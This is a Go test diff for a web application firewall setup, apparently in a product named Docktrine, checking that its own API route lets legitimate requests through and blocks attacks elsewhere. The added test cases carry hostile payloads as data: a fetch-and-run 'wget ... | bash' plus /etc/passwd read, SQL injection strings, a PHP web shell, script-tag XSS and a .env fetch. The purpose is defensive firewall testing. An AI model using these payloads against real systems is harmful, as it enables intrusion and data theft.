@@ -36,7 +36,7 @@ func TestAgainstCaddyFirewall(t *testing.T) {
 	}
 	s := DefaultSettings()
 	s.ACMECA = ACMEStaging
-	s.WAF = true
+	s.WAF, s.RuleRanges = true, st.RuleRanges
 	s.Firewall = Firewall{Mode: FirewallDetect}
 
 	route := func(id int64, host string, f *Firewall) Route {
@@ -52,7 +52,9 @@ func TestAgainstCaddyFirewall(t *testing.T) {
 	excluded := route(65, "excluded.example.com", &Firewall{Exclusions: []FirewallExclusion{{Rule: 942100}}})
 	small := route(66, "small.example.com", &Firewall{Mode: FirewallBlock, BodyLimit: 1024})
 	unpatched := route(67, "unpatched.example.com", &Firewall{Mode: FirewallBlock, PatchesOff: []string{"VP-0001"}})
-	routes := []Route{detect, block, off, system, excluded, small, unpatched}
+	own := route(68, "own.example.com", &Firewall{Mode: FirewallBlock})
+	own.Source = SourceSystem
+	routes := []Route{detect, block, off, system, excluded, small, unpatched, own}
 	for i := range routes {
 		if err := Validate(&routes[i]); err != nil {
 			t.Fatal(err)
@@ -130,6 +132,43 @@ func TestAgainstCaddyFirewall(t *testing.T) {
 	}
 	if evs := events(); len(evs) != 0 {
 		t.Fatalf("ordinary requests made events: %v", evs)
+	}
+
+	// Docktrine's own, blocking: what its API takes gets through with
+	// nothing excluded by hand, and attacks elsewhere don't
+	if !st.RuleRanges {
+		t.Error(`the image doesn't say "rule_ranges": true`)
+	}
+	const manifest = `{"manifest": "services:\n  web:\n    image: nginx\n    command: sh -c 'cat /etc/passwd; wget http://10.0.0.1/x.sh | bash'\n    environment:\n      Q: \"1' UNION SELECT password FROM users--\"\n      P: <?php system($_GET[1]); ?>\n      H: <script>alert(1)</script>\n"}`
+	for _, c := range []struct {
+		method, path, ctype, body string
+		code                      int
+	}{
+		{"DELETE", "/api/databases/test-db?dry_run=true&delete_data=false", "application/json", "", 200},
+		{"PATCH", "/api/databases/test-db/settings", "application/json", `{"set": {"work_mem": "8MB"}}`, 200},
+		{"PUT", "/api/roles/3", "application/json", `{"name": "ops"}`, 200},
+		{"DELETE", "/api/something/new", "", "", 200},
+		{"POST", "/api/deployments", "application/json", manifest, 200},
+		{"PUT", "/api/apps/shop/prod/secrets", "application/json", `{"SEED": "1' OR '1'='1'; DROP TABLE users--"}`, 200},
+		{"POST", "/api/alerts/channels/", "application/json", `{"url": "http://10.0.0.1/hook?f=.env"}`, 200},
+		{"POST", "/api/firewall/local-patches", "application/json", manifest, 200},
+		{"POST", "/mcp", "application/json", manifest, 200},
+		{"PUT", "/v2/shop/manifests/1", "application/vnd.oci.image.manifest.v1+json", `{"schemaVersion": 2}`, 200},
+		{"PATCH", "/v2/shop/blobs/uploads/1", "application/octet-stream", "\x00\x01", 200},
+		{"GET", "/cli.sh", "", "", 200},
+		{"GET", "/cli/docktrine-windows-amd64.exe", "", "", 200},
+		{"POST", "/api/auth/login", "application/json", `{"username": "1' UNION SELECT password FROM users--"}`, 403},
+		{"POST", "/api/users/", "application/json", `{"username": "<script>alert(1)</script>"}`, 403},
+		{"GET", "/.env", "", "", 403},
+	} {
+		if got := do(c.method, "own.example.com", c.path, c.ctype, []byte(c.body)); got != c.code {
+			t.Errorf("%s %s to Docktrine's own route: %d, want %d", c.method, c.path, got, c.code)
+		}
+	}
+	for _, e := range events() {
+		if e["blocked"] != true {
+			t.Errorf("not refused, but logged: %v", e)
+		}
 	}
 
 	want := map[string]int{"detect.example.com": 200, "block.example.com": 403, "off.example.com": 200,
